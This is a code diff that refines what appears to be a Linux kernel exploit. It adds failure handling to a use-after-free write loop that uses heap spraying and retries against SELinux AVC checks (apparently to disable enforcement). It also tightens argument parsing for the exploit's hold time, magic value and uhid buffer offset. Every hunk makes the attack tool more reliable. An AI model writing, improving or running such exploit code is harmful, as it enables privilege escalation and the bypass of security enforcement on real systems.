@@ -1772,6 +1772,7 @@ static int direct_uaf_write_ex("""
                  * the next one, so repeated rounds do not retry the same
                  * node.  ncand == 1 keeps the old behavior. */
                 int ci = rep_n - 1 - (round % rep_n);
+                int wfail = 0;
 
                 /* The AVC decision stays cached after the first denial, so a
                  * later round may find no new node.  Retry the known node a
@@ -1792,6 +1793,8 @@ static int direct_uaf_write_ex("""
                            ci, t + 1, enf);
                     if (enf == 0) avc_ok = 1;
                 }
+                if (wfail)
+                    break;
             } else if (cur_mode == 1) {
                 for (int ci = 0; ci < rep_n; ci++) {
                     (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
@@ -2802,6 +2805,7 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
             "                    if (direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
             "                                         spread_ms) < 0) {\n"
             "                        fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
+            "                        wfail = 1;\n"
             "                        break;\n"
             "                    }\n"
             "                    spray_drain();\n"
@@ -3847,12 +3851,15 @@ out:
     }"""
     _new = r'''    const char *rdesc = argv[1];
     char *end = NULL;
-    long hold_l = strtol(argv[2], &end, 10);
+    long hold_l;
     int noread = 0;
     int ai = 3;
     int hold;
 
-    if (!end || *end != 0 || hold_l < 0 || hold_l > 3600000L) {
+    errno = 0;
+    hold_l = strtol(argv[2], &end, 10);
+    if (errno != 0 || end == argv[2] || *end != 0 ||
+        hold_l < 0 || hold_l > 3600000L) {
         fprintf(stderr, "invalid hold_ms (0..3600000)\n");
         return 2;
     }
@@ -3862,7 +3869,7 @@ out:
         ai++;
     }
     if (ai < argc) {
-        unsigned long magic;
+        unsigned long long magic_ull;
         long off;
 
         if (ai + 1 >= argc) {
@@ -3871,19 +3878,22 @@ out:
             return 2;
         }
         end = NULL;
-        magic = strtoul(argv[ai], &end, 0);
-        if (!end || *end != 0 || magic > 0xffffffffUL) {
+        errno = 0;
+        magic_ull = strtoull(argv[ai], &end, 0);
+        if (errno != 0 || end == argv[ai] || *end != 0 ||
+            magic_ull > 0xffffffffULL) {
             fprintf(stderr, "invalid magic: %s\n", argv[ai]);
             return 2;
         }
         end = NULL;
+        errno = 0;
         off = strtol(argv[ai + 1], &end, 10);
-        if (!end || *end != 0 || off < 0 ||
-            off + 4 > (long)sizeof(((struct uhid_event *)0)->u.input2.data)) {
+        if (errno != 0 || end == argv[ai + 1] || *end != 0 || off < 0 ||
+            off > (long)sizeof(((struct uhid_event *)0)->u.input2.data) - 4L) {
             fprintf(stderr, "invalid offset: %s\n", argv[ai + 1]);
             return 2;
         }
-        g_magic = magic;
+        g_magic = (unsigned long)magic_ull;
         g_magic_off = (int)off;
         printf("magic=0x%lx at data[%d]\n", g_magic, g_magic_off);
         ai += 2;
